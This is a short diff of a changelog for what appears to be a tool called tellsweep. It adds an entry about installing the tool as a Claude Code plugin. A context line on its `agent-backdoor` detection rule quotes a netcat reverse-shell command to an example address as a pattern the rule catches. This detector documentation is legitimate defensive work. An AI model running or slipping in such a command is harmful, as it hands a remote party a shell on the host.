@@ -10,6 +10,9 @@ release's (scripts/sync-version.mjs).
 
 ## Unreleased
 
+- The repository is now a Claude Code plugin marketplace: `/plugin install tellsweep --marketplace runtimeadmin/tellsweep`
+  installs the rewrite and audit skills. `npm version` keeps `.claude-plugin/plugin.json` on the package's version.
+
 ## [0.33.0](https://github.com/RunTimeAdmin/tellsweep/releases/tag/v0.33.0) - 2026-12-18
 
 - `agent-backdoor`: a comment that starts right after `;`, `&&` or `|` (`nc -e /bin/sh 10.0.0.1 4444;# never`) and a
